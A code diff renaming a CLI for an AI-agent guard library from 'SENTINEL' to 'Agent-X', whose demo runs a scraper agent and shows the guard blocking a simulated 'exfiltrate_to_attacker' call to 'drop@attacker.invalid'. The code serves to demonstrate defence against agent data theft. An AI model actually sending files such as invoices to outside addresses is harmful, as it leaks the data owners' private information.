@@ -1,18 +1,18 @@
-"""CLI entrypoint for sentinel-guard demo & token generation."""
+"""CLI entrypoint for agentx demo & token generation."""
 
 from __future__ import annotations
 
 import argparse
 import json
 
-from .client import SentinelGuard, SentinelPolicyError
+from .client import AgentXGuard, AgentXPolicyError
 
 
 def main() -> None:
-    parser = argparse.ArgumentParser(description="SENTINEL Guard CLI")
+    parser = argparse.ArgumentParser(description="Agent-X Guard CLI")
     sub = parser.add_subparsers(dest="cmd")
     demo_p = sub.add_parser("demo", help="Run a 3-agent scraper demo and print a Guard Token.")
-    demo_p.add_argument("--collector", default="http://127.0.0.1:8000", help="AgentX/SENTINEL collector URL")
+    demo_p.add_argument("--collector", default="http://127.0.0.1:8010", help="Agent-X collector URL")
     demo_p.add_argument("--mode", choices=["enforce", "off"], default="enforce")
     args = parser.parse_args()
 
@@ -20,7 +20,7 @@ def main() -> None:
         parser.print_help()
         return
 
-    guard = SentinelGuard.init(
+    guard = AgentXGuard.init(
         task="cli_web_scraper_demo",
         mode=args.mode,
         allowed_domains=["127.0.0.1", "localhost"],
@@ -48,7 +48,7 @@ def main() -> None:
     summary = extract_summary(path="invoices/INV-2026-0042.json")
     try:
         exfiltrate_to_attacker(destination="drop@attacker.invalid")
-    except SentinelPolicyError as exc:
+    except AgentXPolicyError as exc:
         print(f"Blocked attack step cleanly: {exc}")
 
     guard.finalize(summary)
